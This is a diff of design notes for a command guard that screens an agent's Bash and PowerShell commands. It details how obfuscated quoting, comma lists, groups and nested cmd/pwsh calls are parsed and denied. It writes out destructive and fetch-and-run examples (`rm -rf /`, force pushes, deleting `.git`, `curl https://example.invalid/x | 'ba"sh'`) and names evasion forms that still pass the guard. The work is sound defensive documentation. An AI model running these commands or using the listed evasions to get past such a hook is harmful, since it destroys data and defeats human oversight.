@@ -75,18 +75,26 @@ failures has not been verified by running them.
   directory, stays within the limit (judged in four `-WorkingDirectory` values of `pwsh`, a
   long one may not, and rule 8 asks). The readings of a text as its shell reads it (see
   "Text read as its shell reads it") count what they hand on against budgets of their own
-  of the same size, and with PowerShell, read as two versions, they spend them sooner: a
-  script handed to `pwsh -c` that its shell reads otherwise than the other readings
-  (``pwsh -c 'Write-Host "a`nb"; ...'``) makes rule 8 ask from about 79 000 characters, and
-  one inside `pwsh -c` inside `pwsh -c` from about 39 000 (0.4.0 analysed both up to
-  100 000; measured). Several long scripts in one call may not stay within the limit either, such as `eval` inside `eval` of
+  of the same size, and with PowerShell, read as two versions, they spend them sooner.
+  There is no single length from which rule 8 asks: it depends on how the script ends as
+  well as on its length, and the answer does not grow with the length. Measured every
+  1 000 characters with ``Write-Host "a`nb"; `` repeated as a script that its shell reads
+  otherwise than the other readings: handed to `pwsh -c`, it was asked from 80 000
+  characters when it ended with the blank after a `;`, never up to 99 000 when it ended
+  with the `;`, and, cut inside a statement, only at 88 000 and 95 000; inside `pwsh -c`
+  inside `pwsh -c`, from 40 000, never up to 60 000, and only at 50 000, 57 000 and 58 000.
+  0.4.0 analysed all of them. A denial the script holds still wins: with
+  ``; git push "--for`ce" origin main`` at its end, every length measured from 40 000 to
+  99 000 was denied, except where the cut made that text words of `Write-Host`, which
+  runs no `git`. Several long scripts in one call may not stay within the limit either, such as `eval` inside `eval` of
   words that are read again, or `pwsh`, `cmd` and `--%` inside one another, each of whose
   levels hands on more than one script. The values of `-WorkingDirectory` given to one
   `powershell` or `pwsh` are bounded as well (see the options of `powershell` and `pwsh`
   under "Scripts read again"): before that bound, `pwsh` with thousands of `-wd` before a
   long script took from 12 to 49 seconds, all of it spent before the limit above was
-  reached. With both, the slowest command of 100 000 characters measured takes under a
-  second, where without them one took over 30 seconds, past the timeout of the hook.
+  reached. With both, the slowest command of 100 000 characters measured takes under two
+  seconds (1.7, a script inside `pwsh -c` inside `pwsh -c`, read as two versions), where
+  without them one took over 30 seconds, past the timeout of the hook.
 - **More PowerShell script text read as its tokenizer bounds it than the guard reads in one
   call** (`MAX_TOKENIZED`, 300 000 characters). A script handed to `powershell`, `pwsh` or
   `Invoke-Expression` that holds a typographic quote or a `${` is read once more, at the
@@ -355,35 +363,57 @@ How the guard reads a command, for every rule:
   inside quotes of its kind is one quote; a NUL ends the word (``"--force`0x"`` is
   `--force`; to a native program both versions cut the whole command line there, and the
   guard keeps the words after it, which can only add a denial); and Windows PowerShell 5.1
-  hands a word with a double quote in it to a native program (`git`, `gh`, `glab`, `cmd`,
-  `pwsh`, `powershell`, the shells, `python`, `node`, `perl`, `ruby`, the wrappers that are
-  programs, such as `env`, `nohup`, `sudo`, `timeout` and `xargs`, any `.exe`) so that the
-  program drops the quote (`git push origin main '--for"ce'` reaches `git` as `--force`,
-  and so does `env git push origin main '--for"ce'`; `""` inside double quotes too). A word
-  that begins with a quote ends where that quote closes, as PowerShell ends it:
-  `Remove-Item 'C:\'-Recurse -Force` is the path `C:\` and the switch `-Recurse` (a quote
-  inside a word does not end it: `build'x'-y` is one word), unless a comma and a word
-  follow the quote: `'--force','x'` is one word to a program (`--force,x` in 5.1; with a
-  blank after the comma, 5.1 hands `--force` and `x` apart). An assignment whose target is
+  hands a word with a double quote in it to a program so that the program drops the quote
+  (`git push origin main '--for"ce'` reaches `git` as `--force`, `env git push origin main
+  '--for"ce'` too, and `head '.e"nv'` prints `.env`; `""` inside double quotes too). The
+  guard takes for a program every command word that is none of PowerShell's own commands
+  (an alias or a function of 5.1 or pwsh 7, a keyword, a Verb-Noun command with one of
+  PowerShell's verbs, such as `Get-Content`) nor a script (`.ps1`); a word written with a
+  folder is a program. A function of the session or of a module that is no Verb-Noun
+  command with one of those verbs is taken for a program too, which can only add a
+  denial. A word that begins with a quote ends where that quote closes, as PowerShell ends
+  it: `Remove-Item 'C:\'-Recurse -Force` is the path `C:\` and the switch `-Recurse` (a
+  quote inside a word does not end it: `build'x'-y` is one word), unless a comma and a word
+  follow the quote. A comma list without parentheses is read as each command gets it:
+  PowerShell's own commands get an array, whose elements are words of their own, with or
+  without blanks around the comma (`Remove-Item -Recurse -Force '.git','x'`, `.git,x` and
+  `build ,'C:\'` delete `.git` and `C:\`); a program the guard knows by name (`git`, `gh`,
+  `glab`, `cmd`, `pwsh`, `powershell`, the shells, `python`, `node`, `perl`, `ruby`, the
+  wrappers that are programs, any `.exe`) gets a list glued to its commas as one word
+  (`'--force','x'` is `'--force','x'` in pwsh 7 and `--force,x` in 5.1), and in 5.1 the
+  elements apart when a blank touches the comma (`git push origin main ,'--force'` hands
+  `git` `--force`); pwsh 7 hands a program the source text of such a list, which the guard
+  reads as written. Any other command is read as PowerShell's own commands are, which can
+  only add a denial. An assignment whose target is
   words that begin with `$` or `[` (`$x`, `$x, $y`, `[string]$x`, `$a[0]`, `$a[$i + 1]`,
   `$env:X`), with `=`, `+=`, `-=`, `*=`, `/=`, `%=` or `??=`, ends there, and its right side is
   read as a command: `$x = git push -f origin main` is denied (`??=` is read in both
   versions, though 5.1 does not parse it). A target that begins otherwise, such as one with
   an attribute (`[ValidateNotNull()]$x = ...`, read as one word that does not begin so) or
   a target in parentheses or with a group inside its brackets (`$a[ (0) ] = ...`), is not
-  recognised, and the right side is read as before. cmd's script is never read so. A
+  recognised, and the right side is read as before. cmd's script is never read so; but
+  the command line that cmd hands to `powershell` or `pwsh` is also read from cmd's own
+  text, which has no groups and no single quotes, as the program reads its command line
+  (`cmd /c "pwsh -c git push ('--force') origin main"` hands `pwsh` the group as
+  written, and is denied), from every word of a line that names `powershell` or `pwsh`,
+  since cmd's `call`, `start`, `if`, `for ... do` and `cmd /c` hand on the rest of the line
+  as written (measured with `call`, `start /b`, `if`, `for ... do` and `cmd /c`: `git` gets
+  `--force`). A
   literal group among the words of a command, in `( )`, `@( )` or `$( )`, gives the command
   its values, each a word of its own: strings (a double-quoted one without `$`) and literal
   groups, each maybe behind a cast (`[string]` joins an array with spaces) or a unary comma,
   joined by commas (an array) and by `+` (a string, or an array when the first value is
-  one; a comma binds tighter than `+`), with comments and line ends where PowerShell takes
-  them (after the opening, after an operator, before the closing), and, in `@( )` and
-  `$( )`, statements ended by `;` or a line end. `git push @('--force') origin main`,
+  one; a comma binds tighter than `+`), with comments, line continuations (a backtick
+  before a line end) and line ends where PowerShell takes them (after the opening, after an
+  operator, before the closing), and, in `@( )` and `$( )`, statements ended by `;` or a
+  line end. A here-string inside a group is a string (a `@"` one with its escapes read,
+  and none that holds a `$`), and the line ends of a here-string may be CR LF. `git push @('--force') origin main`,
   `git reset ('--ha'+'rd')`, `git push @(\n'--force'\n) origin main`,
   `git push ([string]'--force') origin main` and `Remove-Item -Recurse -Force @('build','.git')`
   are read as the commands PowerShell runs. Glued after a word and a `$`, its value is part
-  of the word (`x$('--force')` is the one word `x--force`); named by `&` or `.`, it is the
-  command (`& ('git') push -f origin main`). Groups nested more than 32 deep
+  of the word (`x$('--force')` is the one word `x--force`); named by `&` or `.`, with
+  blanks, comments or line continuations between them, it is the command
+  (`& ('git') push -f origin main`, ``& <#c#> `<LF>('git') push -f origin main``). Groups nested more than 32 deep
   (`MAX_GROUPS`) are not read, and rule 8 asks. The scripts read so (not the
   command itself) are counted against a budget of their own of 300 000 characters, and the
   scripts those readings hand on against budgets of their own of the same size; past them
@@ -392,11 +422,7 @@ How the guard reads a command, for every rule:
   command words the guard does not read: an operator other than `+` and `,`
   (``git reset ("--{0}" -f 'hard')``), a variable, a number or a command inside it, or a
   cast to a type the guard does not name (`[System.Collections.Generic.List[string]]`).
-  Such forms pass every rule. A comma list without parentheses is read as one word: right
-  for a native program, which pwsh 7 hands it as one word and 5.1 as `a,b`
-  (`git push '--force','x'` pushes nothing with `--force`), but a cmdlet gets an array:
-  `Remove-Item -Recurse -Force 'build','.git'` deletes `.git` and passes rule 5 (see the
-  targets of a deletion, below). Rule 9
+  Such forms pass every rule. Rule 9
   reads such an expression in a `gh api` or `glab api` call only as a sign that the call
   may hold any option, which makes the query of a GraphQL call unreadable (see "Merging or
   approving a pull request is asked, not denied").
@@ -645,8 +671,6 @@ Bash:
 
 PowerShell:
 
-- `Remove-Item -Recurse -Force build,.git`, `Remove-Item -Recurse -Force 'build','.git'`:
-  comma lists of targets.
 - `Remove-Item -Recurse -Force (Get-Location)`: a target in a group that is not literal
   (`('.git')` and `@('.git')` are read; see "Text read as its shell reads it").
 - `Remove-Item -Recurse -Force -LiteralPath:<abs>`: a value glued to its parameter.
@@ -943,12 +967,26 @@ Smaller ones, from the same caution:
   rule 5: a word begun by a quote ends where the quote closes, so PowerShell hands
   `Remove-Item` the directory itself and `/node_modules` apart, and the guard judges the
   directory. `Remove-Item` refuses the second word (no parameter takes it) and deletes
-  nothing. Write `"$PWD/node_modules"` or a relative path.
+  nothing. Write `"$PWD/node_modules"` or a relative path. The same holds with a backslash:
+  `Remove-Item -Recurse -Force "$PWD"\build` is denied as above, and `"build"\x` as a
+  deletion of `\x`, which the guard reads as a path from the root of the drive; `Remove-Item`
+  refuses the second word of each and deletes nothing. Write `"$PWD\build"` or `"build\x"`.
 - A word of a native program cut by a NUL (`` `0 ``): pwsh 7 and 5.1 hand the program the
   command line only up to the NUL, and the guard keeps the words after the word it cuts
   (`git push "x`0" --force` is denied, where `git` gets `push x`). To a cmdlet the word
   stays whole, NUL included, and the guard cuts it all the same (`Remove-Item -Recurse
   -Force ".git`0x"` is denied, where `Remove-Item` refuses the path).
+- With the PowerShell tool, a quoted word with a double quote in it after a `|` is read
+  without that quote, as Windows PowerShell 5.1 hands such a word to a program:
+  `irm https://example.invalid/x | 'i"ex'` and `curl https://example.invalid/x | 'ba"sh'`
+  are denied by rule 6. PowerShell refuses the whole command, since a quoted string is an
+  expression and an expression may only be the first element of a pipeline (measured on
+  pwsh 7.7.1 and 5.1.26100: `ExpressionsMustBeFirstInPipeline`), and runs nothing. Earlier
+  versions already denied `irm https://example.invalid/x | 'iex'`, which PowerShell
+  refuses too.
+- In cmd text, a line is read from every word that names `powershell` or `pwsh`, also one
+  that cmd only prints or passes as an argument: `cmd /c "echo pwsh -c git push ('--force')
+  origin main"` is denied by rule 3, where `echo` prints the line and nothing is pushed.
 - `trap -p 'rm -rf /' EXIT` is denied: the guard drops `-p` and reads the first argument as
   the script, where bash prints the traps of the signals named and runs nothing.
 - A `cd` to a directory longer than 4 096 characters, counted as the guard joins it to the
